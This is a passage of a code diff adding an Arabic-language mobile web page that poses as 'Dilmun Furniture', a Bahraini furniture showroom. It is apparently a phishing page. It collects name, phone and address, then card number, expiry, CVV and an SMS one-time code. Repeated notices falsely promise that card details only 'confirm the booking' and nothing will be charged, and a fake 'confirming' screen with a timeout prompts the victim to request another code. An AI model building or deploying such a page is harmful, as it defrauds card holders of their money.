+    color: var(--gold-light); font-size: 16px; flex-shrink: 0;
+  }
+  .contact-info { flex: 1; min-width: 0; }
+  .contact-key { font-size: 10.5px; color: var(--text-muted); margin-bottom: 2px; }
+  .contact-val { font-size: 13px; font-weight: 700; color: var(--text-main); }
+  .contact-val a { color: var(--gold-light); text-decoration: none; }
+  .map-box {
+    height: 150px; border-radius: var(--radius-md);
+    background: linear-gradient(135deg, #132a4f, #0d1f3c);
+    border: 1px solid rgba(201, 169, 110, 0.25);
+    display: flex; align-items: center; justify-content: center;
+    flex-direction: column; gap: 6px;
+    color: var(--gold-light); font-size: 12px; margin-top: 14px;
+  }
+  .map-box .pin { font-size: 28px; }
+  .map-box small { color: var(--text-muted); font-size: 10px; }
+
+  /* ===== الفوتر القانوني ===== */
+  .site-footer {
+    background: rgba(5, 12, 26, 0.95);
+    border-top: 1px solid rgba(201, 169, 110, 0.25);
+    padding: 22px 16px 26px;
+    margin-top: 24px;
+  }
+  .footer-inner { max-width: 520px; margin: 0 auto; }
+  .footer-brand {
+    display: flex; align-items: center; gap: 10px; margin-bottom: 14px;
+  }
+  .footer-emblem {
+    width: 32px; height: 32px; border-radius: 50%;
+    background: linear-gradient(135deg, var(--gold-light), var(--gold), var(--gold-dark));
+    display: flex; align-items: center; justify-content: center; flex-shrink: 0;
+  }
+  .footer-emblem svg { width: 16px; height: 16px; fill: #081226; }
+  .footer-brand-name { font-size: 13px; font-weight: 800; color: var(--gold-light); }
+  .footer-brand-sub { font-size: 9px; color: var(--text-muted); letter-spacing: 1.2px; }
+
+  .footer-legal {
+    font-size: 11px; color: var(--text-muted); line-height: 1.85;
+    margin-bottom: 14px;
+  }
+  .footer-legal strong { color: var(--gold-light); font-weight: 700; }
+
+  .footer-links {
+    display: flex; flex-wrap: wrap; gap: 6px 14px; margin-bottom: 14px;
+  }
+  .footer-links a {
+    font-size: 11px; color: var(--gold-light); text-decoration: none;
+    border-bottom: 1px dotted rgba(201, 169, 110, 0.4);
+    padding-bottom: 1px;
+  }
+  .footer-links a:active { color: var(--gold); }
+
+  .footer-badges {
+    display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 14px;
+  }
+  .f-badge {
+    font-size: 9.5px; font-weight: 700; color: var(--gold-light);
+    background: var(--gold-soft); border: 1px solid rgba(201, 169, 110, 0.25);
+    border-radius: 20px; padding: 4px 9px;
+  }
+  .footer-social {
+    display: flex; gap: 8px; margin-bottom: 14px;
+  }
+  .footer-social a {
+    width: 34px; height: 34px; border-radius: 9px;
+    background: rgba(201, 169, 110, 0.1); border: 1px solid rgba(201, 169, 110, 0.28);
+    display: flex; align-items: center; justify-content: center;
+    color: var(--gold-light); font-size: 13px; text-decoration: none;
+  }
+  .footer-copy {
+    font-size: 10px; color: var(--text-muted); text-align: center;
+    padding-top: 12px; border-top: 1px solid rgba(255, 255, 255, 0.06);
+    line-height: 1.7;
+  }
+
+  /* ===== إشعار ===== */
+  .toast {
+    position: fixed; bottom: 24px; left: 50%;
+    transform: translateX(-50%) translateY(20px);
+    background: #1c3866; color: var(--gold-light);
+    border: 1px solid var(--gold-border);
+    padding: 11px 20px; border-radius: 14px;
+    font-size: 13px; font-weight: 700;
+    opacity: 0; pointer-events: none;
+    transition: opacity 0.3s, transform 0.3s;
+    z-index: 99; max-width: 90%; text-align: center;
+  }
+  .toast.show { opacity: 1; transform: translateX(-50%) translateY(0); }
+
+  .ltr { direction: ltr; text-align: left; }
+  .center { text-align: center; }
+  .spaced { letter-spacing: 2px; font-variant-numeric: tabular-nums; }
+
+  /* شريط أمان الدفع */
+  .secure-bar {
+    display: flex; align-items: center; justify-content: center; gap: 8px;
+    padding: 9px 12px; border-radius: var(--radius-sm);
+    background: rgba(79, 183, 131, 0.08);
+    border: 1px solid rgba(79, 183, 131, 0.3);
+    font-size: 11px; font-weight: 700; color: var(--success);
+    margin-bottom: 14px;
+  }
+  .secure-bar svg { width: 14px; height: 14px; fill: var(--success); flex-shrink: 0; }
+
+  @media (max-width: 360px) {
+    .hero-title { font-size: 21px; }
+    .field-row { flex-direction: column; gap: 14px; }
+    .meta-val { font-size: 11.5px; }
+    .otp-inputs { gap: 5px; }
+    .otp-inputs input { width: 40px; height: 48px; font-size: 18px; }
+    .features { grid-template-columns: 1fr; }
+    .stats-grid { grid-template-columns: 1fr 1fr; }
+  }
+</style>
+</head>
+<body>
+
+<!-- شريط الثقة العلوي -->
+<div class="trust-strip">
+  <span><span class="dot">●</span> اتصال آمن SSL</span>
+  <span><span class="dot">●</span> معرض مرخص رسمياً</span>
+  <span><span class="dot">●</span> دفع آمن ومشفّر</span>
+</div>
+
+<header class="topbar">
+  <div class="topbar-brand">
+    <div class="topbar-emblem">
+      <svg viewBox="0 0 24 24"><path d="M12 2L2 7v10l10 5 10-5V7L12 2zm0 2.18l6.9 3.45L12 11.09 5.1 7.63 12 4.18zM4 9.09l7 3.5v7.82l-7-3.5V9.09zm9 11.32v-7.82l7-3.5v7.82l-7 3.5z"/></svg>
+    </div>
+    <div>
+      <div class="topbar-title">معرض ديلمون</div>
+      <div class="topbar-sub">DILMUN FURNITURE • س.ت 78421</div>
+    </div>
+  </div>
+  <div class="topbar-badge">حجز طلب</div>
+</header>
+
+<main class="app">
+
+  <!-- 1. الصفحة الرئيسية -->
+  <section class="page active" id="page-home">
+    <div class="hero-glass">
+      <div class="hero-photo"></div>
+      <div class="hero-photo-2"></div>
+      <div class="hero-veil"></div>
+      <div class="hero-shine"></div>
+
+      <div class="hero-glass-inner">
+        <div class="hero-emblem">
+          <svg viewBox="0 0 24 24"><path d="M12 2L2 7v10l10 5 10-5V7L12 2zm0 2.18l6.9 3.45L12 11.09 5.1 7.63 12 4.18zM4 9.09l7 3.5v7.82l-7-3.5V9.09zm9 11.32v-7.82l7-3.5v7.82l-7 3.5z"/></svg>
+        </div>
+        <h1 class="hero-title">معرض ديلمون<br>للأثاث المنزلي الفاخر</h1>
+        <p class="hero-latin">DILMUN FURNITURE</p>
+        <div class="hero-divider"></div>
+        <p class="hero-text">
+          أهلاً وسهلاً بكم في معرض ديلمون.<br>
+          نقدّم لكم أفخم قطع الأثاث المنزلي<br>
+          بتصاميم عصرية وجودة تستحق ثقتكم.
+        </p>
+
+        <div class="features">
+          <div class="feature">
+            <div class="feature-icon">✦</div>
+            <div>
+              <div class="feature-title">جودة فاخرة</div>
+              <div class="feature-desc">خامات أصيلة وتشطيب متقن</div>
+            </div>
+          </div>
+          <div class="feature">
+            <div class="feature-icon">◈</div>
+            <div>
+              <div class="feature-title">تصاميم عصرية</div>
+              <div class="feature-desc">قطع تناسب كل الأذواق</div>
+            </div>
+          </div>
+          <div class="feature">
+            <div class="feature-icon">◉</div>
+            <div>
+              <div class="feature-title">توصيل منظم</div>
+              <div class="feature-desc">موعد توصيل حسب اختياركم</div>
+            </div>
+          </div>
+          <div class="feature">
+            <div class="feature-icon">◆</div>
+            <div>
+              <div class="feature-title">خدمة موثوقة</div>
+              <div class="feature-desc">متابعة كاملة لحجزكم</div>
+            </div>
+          </div>
+        </div>
+
+        <button class="btn btn-gold" id="btn-start">ابدأ حجز طلبك</button>
+      </div>
+    </div>
+
+    <!-- شارات الثقة -->
+    <div class="trust-badges" style="margin-top:16px;">
+      <div class="t-badge"><div class="t-ico">🔒</div><div>دفع آمن ومشفّر<small>SSL 256-bit</small></div></div>
+      <div class="t-badge"><div class="t-ico">✅</div><div>معرض مرخص<small>س.ت 78421</small></div></div>
+      <div class="t-badge"><div class="t-ico">🚚</div><div>توصيل وتركيب<small>داخل البحرين</small></div></div>
+      <div class="t-badge"><div class="t-ico">🛡️</div><div>ضمان الأثاث<small>حسب النوع</small></div></div>
+    </div>
+
+    <!-- آراء العملاء -->
+    <div class="card">
+      <div class="section-title">ماذا يقول عملاؤنا</div>
+      <div class="testimonial">
+        <div class="t-head">
+          <div class="t-avatar">أ</div>
+          <div>
+            <div class="t-name">أحمد المناعي</div>
+            <div class="t-city">المنامة</div>
+          </div>
+          <div class="t-stars">★★★★★</div>
+        </div>
+        <div class="t-body">خدمة ممتازة وأثاث فخم جداً، التوصيل كان في الموعد بالضبط. أنصح به بشدة.</div>
+      </div>
+      <div class="testimonial">
+        <div class="t-head">
+          <div class="t-avatar">ف</div>
+          <div>
+            <div class="t-name">فاطمة الكعبي</div>
+            <div class="t-city">المحرق</div>
+          </div>
+          <div class="t-stars">★★★★★</div>
+        </div>
+        <div class="t-body">غرفة النوم اللي طلبتها كانت أحلى من الصور، والتركيب كان احترافي.</div>
+      </div>
+      <div class="testimonial">
+        <div class="t-head">
+          <div class="t-avatar">ع</div>
+          <div>
+            <div class="t-name">علي الدوسري</div>
+            <div class="t-city">الرفاع</div>
+          </div>
+          <div class="t-stars">★★★★☆</div>
+        </div>
+        <div class="t-body">تعامل راقي وجودة عالية، خاصة كبت الملابس. شكراً لكم.</div>
+      </div>
+    </div>
+
+    <!-- روابط سريعة -->
+    <div class="btn-row" style="margin-bottom:16px;">
+      <button class="btn btn-outline" id="btn-about-home">من نحن</button>
+      <button class="btn btn-outline" id="btn-contact-home">تواصل معنا</button>
+    </div>
+  </section>
+
+  <!-- 2. بيانات الطلب -->
+  <section class="page" id="page-order">
+    <div class="page-head">
+      <button class="back-btn" id="back-home">→</button>
+      <h2 class="page-head-title">بيانات الطلب</h2>
+      <span class="page-head-step">الخطوة 1 من 3</span>
+    </div>
+
+    <div class="steps">
+      <span class="step-dot current"></span>
+      <span class="step-dot"></span>
+      <span class="step-dot"></span>
+    </div>
+
+    <div class="card">
+      <div class="field">
+        <label for="f-name">الاسم الكامل</label>
+        <input type="text" id="f-name" placeholder="أدخل اسمك الثلاثي">
+      </div>
+      <div class="field">
+        <label for="f-phone">رقم الهاتف</label>
+        <input type="tel" id="f-phone" placeholder="مثال: 33001234" inputmode="tel">
+      </div>
+      <div class="field">
+        <label for="f-region">المنطقة</label>
+        <input type="text" id="f-region" placeholder="المحافظة / المنطقة / العنوان">
+      </div>
+      <div class="field">
+        <label for="f-type">نوع الأثاث</label>
+        <div class="select-wrap">
+          <select id="f-type">
+            <option value="" disabled selected>— اختر نوع الأثاث —</option>
+            <option value="طاولة طعام">طاولة طعام</option>
+            <option value="طاولة خدمة">طاولة خدمة</option>
+            <option value="طاولة ضيافة">طاولة ضيافة</option>
+            <option value="كبت ملابس">كبت ملابس</option>
+            <option value="غرفة نوم">غرفة نوم</option>
+            <option value="سرير">سرير</option>
+            <option value="سرير مدمج">سرير مدمج</option>
+            <option value="كنب">كنب</option>
+          </select>
+        </div>
+      </div>
+      <div class="field-row">
+        <div class="field">
+          <label for="f-amount">المبلغ المطلوب (د.ب)</label>
+          <input type="number" id="f-amount" placeholder="5.000" min="0" step="0.001" inputmode="decimal" value="5.000">
+        </div>
+        <div class="field">
+          <label for="f-date">تاريخ التوصيل المطلوب</label>
+          <input type="date" id="f-date">
+        </div>
+      </div>
+
+      <div class="hint-gold">
+        <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+        <span>يرجى التأكد من صحة البيانات المدخلة، سيتم عرضها للمراجعة قبل تأكيد الحجز.</span>
+      </div>
+
+      <button class="btn btn-gold" id="btn-to-review">متابعة إلى المراجعة</button>
+    </div>
+  </section>
+
+  <!-- 3. مراجعة الحجز -->
+  <section class="page" id="page-review">
+    <div class="page-head">
+      <button class="back-btn" id="back-order">→</button>
+      <h2 class="page-head-title">مراجعة الحجز</h2>
+      <span class="page-head-step">الخطوة 2 من 3</span>
+    </div>
+
+    <div class="steps">
+      <span class="step-dot done"></span>
+      <span class="step-dot current"></span>
+      <span class="step-dot"></span>
+    </div>
+
+    <div class="card">
+      <div class="review-list">
+        <div class="review-item">
+          <span class="review-key">الاسم الكامل</span>
+          <span class="review-val" id="rv-name">—</span>
+        </div>
+        <div class="review-item">
+          <span class="review-key">رقم الهاتف</span>
+          <span class="review-val ltr" id="rv-phone" style="text-align:left; direction:ltr;">—</span>
+        </div>
+        <div class="review-item">
+          <span class="review-key">المنطقة</span>
+          <span class="review-val" id="rv-region">—</span>
+        </div>
+        <div class="review-item">
+          <span class="review-key">نوع الأثاث</span>
+          <span class="review-val gold" id="rv-type">—</span>
+        </div>
+        <div class="review-item">
+          <span class="review-key">المبلغ المطلوب</span>
+          <span class="review-val gold" id="rv-amount">—</span>
+        </div>
+        <div class="review-item">
+          <span class="review-key">تاريخ التوصيل</span>
+          <span class="review-val gold" id="rv-date">—</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="hint-gold">
+      <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+      <span>يرجى مراجعة البيانات أعلاه بدقة. يمكنك الرجوع لتعديلها قبل المتابعة إلى الدفع.</span>
+    </div>
+
+    <div class="btn-row">
+      <button class="btn btn-outline" id="btn-edit">تعديل</button>
+      <button class="btn btn-gold" id="btn-to-payment">متابعة إلى الدفع</button>
+    </div>
+  </section>
+
+  <!-- 4. اختيار طريقة الدفع -->
+  <section class="page" id="page-payment">
+    <div class="page-head">
+      <button class="back-btn" id="back-review">→</button>
+      <h2 class="page-head-title">طريقة الدفع</h2>
+      <span class="page-head-step">الخطوة 3 من 3</span>
+    </div>
+
+    <div class="steps">
+      <span class="step-dot done"></span>
+      <span class="step-dot done"></span>
+      <span class="step-dot current"></span>
+    </div>
+
+    <div class="meta-row">
+      <div class="meta-box">
+        <span class="meta-key">التاريخ والوقت</span>
+        <span class="meta-val" id="live-datetime">—</span>
+      </div>
+      <div class="meta-box">
+        <span class="meta-key">الرقم المرجعي</span>
+        <span class="meta-val" id="ref-inline">—</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <!-- شريط أمان الدفع -->
+      <div class="secure-bar">
+        <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zM9 8V6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9z"/></svg>
+        جميع المعاملات مشفّرة بتقنية SSL 256-bit
+      </div>
+
+      <p style="font-size:13.5px; color:var(--text-soft); line-height:1.8; margin-bottom:14px; text-align:center;">
+        اختر طريقة الدفع المناسبة لك لتأكيد الحجز
+      </p>
+
+      <div class="pay-options">
+        <div class="pay-item" data-key="visa">
+          <div class="pay-icon visa">VISA</div>
+          <div class="pay-info">
+            <div class="pay-name">فيزا كارد</div>
+            <div class="pay-sub">Visa Card — دفع آمن ومباشر</div>
+          </div>
+          <div class="pay-arrow">←</div>
+        </div>
+        <div class="pay-item" data-key="master">
+          <div class="pay-icon master">MC</div>
+          <div class="pay-info">
+            <div class="pay-name">ماستر كارد</div>
+            <div class="pay-sub">Mastercard — حماية مصرفية كاملة</div>
+          </div>
+          <div class="pay-arrow">←</div>
+        </div>
+        <div class="pay-item" data-key="benefit">
+          <div class="pay-icon benefit">BP</div>
+          <div class="pay-info">
+            <div class="pay-name">بنفت باي</div>
+            <div class="pay-sub">Benefit Pay — الدفع المحلي السريع</div>
+          </div>
+          <div class="pay-arrow">←</div>
+        </div>
+      </div>
+
+      <div class="notice">
+        <div class="notice-title">
+          <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+          <span>إشعار رسمي — ضمان تأكيد الحجز فقط</span>
+        </div>
+        <p class="notice-text">
+          إدخال بيانات البطاقة هو إجراء <strong>لضمان تأكيد الطلب وتثبيت الحجز فقط</strong>،
+          ولن يتم <strong>خصم أي مبلغ مالي</strong> من حسابكم في هذه المرحلة.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- 5. بيانات البطاقة -->
+  <section class="page" id="page-card">
+    <div class="page-head">
+      <button class="back-btn" id="back-payment">→</button>
+      <h2 class="page-head-title">بيانات البطاقة</h2>
+      <span class="page-head-step">إتمام الحجز</span>
+    </div>
+
+    <div class="card">
+      <div class="bank-card visa" id="bank-card">
+        <div class="bank-card-top">
+          <div class="bank-chip"></div>
+          <div class="bank-brand" id="bank-brand">CARD</div>
+        </div>
+        <div class="bank-number" id="bank-number">•••• •••• •••• ••••</div>
+        <div class="bank-bottom">
+          <div>
+            <span class="bank-label">Card Holder</span>
+            <span class="bank-val" id="bank-holder">YOUR NAME</span>
+          </div>
+          <div>
+            <span class="bank-label">Expires</span>
+            <span class="bank-val" id="bank-expiry">MM/YY</span>
+          </div>
+        </div>
+      </div>
+
+      <div class="notice">
+        <div class="notice-title">
+          <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+          <span>لن يتم خصم أي مبلغ منكم</span>
+        </div>
+        <p class="notice-text">
+          بيانات البطاقة تُستخدم <strong>فقط لضمان تأكيد الحجز</strong> ولا يتم خصم أي مبلغ مالي.
+        </p>
+      </div>
+
+      <div class="unified-card-box">
+        <div class="unified-row">
+          <span class="u-icon">💳</span>
+          <input type="tel" id="c-number" class="ltr spaced" placeholder="رقم البطاقة 0000 0000 0000 0000" maxlength="19" inputmode="numeric" autocomplete="cc-number">
+          <span class="u-brand-badge" id="brand-badge">VISA</span>
+        </div>
+        <div class="unified-row">
+          <span class="u-icon">👤</span>
+          <input type="text" id="c-name" placeholder="اسم حامل البطاقة" autocomplete="cc-name">
+        </div>
+        <div class="unified-split">
+          <div class="split-col">
+            <span class="u-icon">📅</span>
+            <input type="tel" id="c-expiry" class="center spaced" placeholder="MM/YY" maxlength="5" inputmode="numeric" autocomplete="cc-exp">
+          </div>
+          <div class="split-col">
+            <span class="u-icon">🔒</span>
+            <input type="tel" id="c-cvc" class="center spaced" placeholder="CVV" maxlength="4" inputmode="numeric" autocomplete="cc-csc">
+          </div>
+        </div>
+      </div>
+
+      <div class="err-msg" id="card-error"></div>
+
+      <!-- شريط أمان مصغّر -->
+      <div class="secure-bar" style="margin-top:10px;">
+        <svg viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zM9 8V6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9z"/></svg>
+        اتصال آمن • لا نخزّن بيانات بطاقتك
+      </div>
+
+      <button class="btn btn-gold" id="btn-confirm" disabled style="margin-top:12px;">متابعة — إرسال رمز التحقق</button>
+    </div>
+  </section>
+
+  <!-- 6. رمز التحقق OTP -->
+  <section class="page" id="page-otp">
+    <div class="page-head">
+      <button class="back-btn" id="back-card">→</button>
+      <h2 class="page-head-title">رمز التحقق</h2>
+      <span class="page-head-step">خطوة الأمان</span>
+    </div>
+
+    <div class="card card-gold-top">
+      <div class="otp-head">
+        <div class="otp-shield">
+          <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+        </div>
+        <h3 class="otp-title">أدخل رمز التحقق المرسل إليك</h3>
+        <p class="otp-sub">تم إرسال رمز مكوّن من 6 أرقام إلى هاتفك لتأكيد العملية</p>
+        <div class="otp-verify-line" id="otp-card-line">Verify Card ••••0000</div>
+      </div>
+
+      <div class="otp-inputs" id="otp-inputs">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="0">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="1">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="2">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="3">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="4">
+        <input type="tel" maxlength="1" inputmode="numeric" data-idx="5">
+      </div>
+
+      <div class="err-msg center" id="otp-error" style="text-align:center;"></div>
+      <div class="otp-timer" id="otp-timer"></div>
+
+      <button class="btn btn-gold" id="btn-verify-otp" disabled>تأكيد الحجز</button>
+
+      <div class="resend-link">
+        لم يصلك الرمز؟ <button id="btn-resend" disabled>إعادة إرسال الرمز</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- 7. صفحة انتظار تثبيت الحجز -->
+  <section class="page" id="page-waiting">
+    <div class="card card-gold-top">
+      <div class="waiting-wrap" id="waiting-active">
+        <div class="waiting-spinner">
+          <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+        </div>
+        <h2 class="waiting-title">جاري تثبيت الحجز...</h2>
+        <p class="waiting-sub">
+          يرجى الانتظار، يتم الآن التحقق من بيانات الحجز<br>
+          وتثبيت الطلب في النظام.
+        </p>
+        <div class="waiting-bar">
+          <div class="waiting-bar-fill" id="waiting-bar-fill"></div>
+        </div>
+        <div class="waiting-timer" id="waiting-timer">0 ثانية</div>
+      </div>
+
+      <div class="timeout-box" id="timeout-box">
+        <div class="timeout-title">
+          <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+          <span>انتهت مهلة التثبيت</span>
+        </div>
+        <p class="timeout-text">
+          لم يتم تثبيت الحجز خلال الوقت المحدد.<br>
+          يرجى إعادة إرسال رمز التحقق والمحاولة مرة أخرى.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <!-- 8. التأكيد النهائي -->
+  <section class="page" id="page-confirm">
+    <div class="card card-gold-top">
+      <div class="success-wrap">
+        <div class="success-circle">
+          <svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg>
+        </div>
+        <h2 class="success-title">تم استلام طلب الحجز</h2>
+        <p class="success-sub">
+          شكراً لثقتكم بمعرض ديلمون للأثاث المنزلي الفاخر.<br>
+          تم تسجيل طلب الحجز بنجاح وسيتواصل معكم فريقنا لتأكيد موعد التوصيل.
+        </p>
+
+        <div class="ref-box">
+          <div class="ref-label">الرقم المرجعي للطلب</div>
+          <div class="ref-code" id="final-ref">DLM-00000000-0000</div>
+        </div>
+
+        <div class="status-pill">تم تأكيد الحجز</div>
+
+        <div class="review-list" style="text-align:right; margin-bottom:18px;">
+          <div class="review-item">
+            <span class="review-key">اسم العميل</span>
+            <span class="review-val" id="fin-name">—</span>
+          </div>
+          <div class="review-item">
+            <span class="review-key">نوع الأثاث</span>
+            <span class="review-val gold" id="fin-type">—</span>
+          </div>
+          <div class="review-item">
+            <span class="review-key">المبلغ المطلوب</span>
+            <span class="review-val gold" id="fin-amount">—</span>
+          </div>
+          <div class="review-item">
+            <span class="review-key">موعد التوصيل</span>
+            <span class="review-val gold" id="fin-date">—</span>
+          </div>
+          <div class="review-item">
+            <span class="review-key">طريقة الدفع</span>
+            <span class="review-val" id="fin-pay">—</span>
+          </div>
+        </div>
+
+        <div class="notice" style="text-align:right;">
+          <div class="notice-title">
+            <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+            <span>تنبيه مهم</span>
+          </div>
+          <p class="notice-text">
+            بيانات البطاقة المدخلة هي <strong>لضمان تأكيد الحجز فقط</strong>،
+            ولم يتم <strong>خصم أي مبلغ مالي</strong> من حسابكم.
+          </p>
+        </div>
+
+        <button class="btn btn-gold" id="btn-new">حجز طلب جديد</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- 9. صفحة من نحن -->
+  <section class="page" id="page-about">
+    <div class="page-head">
+      <button class="back-btn" id="back-about">→</button>
+      <h2 class="page-head-title">من نحن</h2>
+    </div>
+
+    <div class="card">
+      <div class="about-hero">
+        <div class="about-hero-label">معرض ديلمون — المنامة، البحرين</div>
+      </div>
+
+      <p class="about-text">
+        <strong style="color:var(--gold-light);">معرض ديلمون للأثاث المنزلي الفاخر</strong> هو أحد المعارض الرائدة في مملكة البحرين،
+        متخصص في توريد وتصنيع قطع الأثاث المنزلي الراقية بأعلى معايير الجودة والخامات الأصيلة.
+      </p>
+      <p class="about-text">
+        تأسس المعرض ليلبي ذوق العملاء الباحثين عن الفخامة والتميّز، مع فريق متخصص
+        في التصميم والتركيب والمتابعة بعد البيع.
+      </p>
+
+      <div class="stats-grid">
+        <div class="stat-box">
+          <div class="stat-num">+15</div>
+          <div class="stat-label">سنة خبرة</div>
+        </div>
+        <div class="stat-box">
+          <div class="stat-num">+3200</div>
+          <div class="stat-label">عميل سعيد</div>
+        </div>
+        <div class="stat-box">
+          <div class="stat-num">100%</div>
+          <div class="stat-label">جودة مضمونة</div>
+        </div>
+      </div>
+
+      <div class="about-text">
+        <strong style="color:var(--gold-light);">لماذا نحن؟</strong><br>
+        • خامات أوروبية وخشب طبيعي عالي الجودة.<br>
+        • تصاميم عصرية وكلاسيكية حسب الطلب.<br>
+        • فريق تركيب محترف داخل البحرين.<br>
+        • خدمة عملاء ومتابعة بعد البيع.<br>
+        • ضمان على جميع المنتجات حسب النوع.
+      </div>
+
+      <div class="hint-gold">
+        <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+        <span>معرض ديلمون مسجل رسمياً في غرفة تجارة وصناعة البحرين برقم سجل تجاري 78421.</span>
+      </div>
+    </div>
+  </section>
+
+  <!-- 10. صفحة تواصل معنا -->
+  <section class="page" id="page-contact">
+    <div class="page-head">
+      <button class="back-btn" id="back-contact">→</button>
+      <h2 class="page-head-title">تواصل معنا</h2>
+    </div>
+
+    <div class="card">
+      <div class="contact-item">
+        <div class="contact-icon">📞</div>
+        <div class="contact-info">
+          <div class="contact-key">هاتف المعرض</div>
+          <div class="contact-val"><a href="tel:+97317000000">+973 1700 0000</a></div>
+        </div>
+      </div>
+      <div class="contact-item">
+        <div class="contact-icon">💬</div>
+        <div class="contact-info">
+          <div class="contact-key">واتساب</div>
+          <div class="contact-val"><a href="https://wa.me/97333000000" target="_blank" rel="noopener">+973 3300 0000</a></div>
+        </div>
+      </div>
+      <div class="contact-item">
+        <div class="contact-icon">✉️</div>
+        <div class="contact-info">
+          <div class="contact-key">البريد الإلكتروني</div>
+          <div class="contact-val"><a href="mailto:info@dilmunfurniture.bh">info@dilmunfurniture.bh</a></div>
+        </div>
+      </div>
+      <div class="contact-item">
+        <div class="contact-icon">📍</div>
+        <div class="contact-info">
+          <div class="contact-key">العنوان</div>
+          <div class="contact-val">شارع المعارض، المنامة، مملكة البحرين</div>
+        </div>
+      </div>
+      <div class="contact-item">
+        <div class="contact-icon">🕒</div>
+        <div class="contact-info">
+          <div class="contact-key">أوقات العمل</div>
+          <div class="contact-val">السبت – الخميس: 9 ص – 9 م</div>
+        </div>
+      </div>
+
+      <div class="map-box">
+        <div class="pin">📍</div>
+        <div>موقع المعرض على الخريطة</div>
+        <small>شارع المعارض، المنامة، البحرين</small>
+      </div>
+
+      <div class="hint-gold" style="margin-top:14px; margin-bottom:0;">
+        <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-6h2v6zm0-8h-2V7h2v2z"/></svg>
+        <span>فريق خدمة العملاء جاهز للرد على استفساراتكم خلال أوقات العمل الرسمية.</span>
+      </div>
+    </div>
+  </section>
+
+</main>
+
+<!-- الفوتر القانوني -->
+<footer class="site-footer">
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <div class="footer-emblem">
+        <svg viewBox="0 0 24 24"><path d="M12 2L2 7v10l10 5 10-5V7L12 2zm0 2.18l6.9 3.45L12 11.09 5.1 7.63 12 4.18zM4 9.09l7 3.5v7.82l-7-3.5V9.09zm9 11.32v-7.82l7-3.5v7.82l-7 3.5z"/></svg>
+      </div>
+      <div>
+        <div class="footer-brand-name">معرض ديلمون للأثاث المنزلي الفاخر</div>
+        <div class="footer-brand-sub">DILMUN FURNITURE</div>
+      </div>
+    </div>
+
+    <p class="footer-legal">
+      <strong>معرض ديلمون للأثاث المنزلي الفاخر</strong> — سجل تجاري رقم 78421،
+      مسجل في غرفة تجارة وصناعة البحرين. جميع الحقوق محفوظة © 2026.
+      هذا الموقع مملوك ومُدار من معرض ديلمون.
+    </p>
+
+    <div class="footer-links">
+      <a href="#policy" onclick="return false;">سياسة الخصوصية</a>
+      <a href="#terms" onclick="return false;">الشروط والأحكام</a>
+      <a href="#returns" onclick="return false;">سياسة الاستبدال والإرجاع</a>
+      <a href="#delivery" onclick="return false;">سياسة التوصيل</a>
+    </div>
+
+    <div class="footer-badges">
+      <span class="f-badge">🔒 SSL آمن</span>
+      <span class="f-badge">✅ معرض مرخص</span>
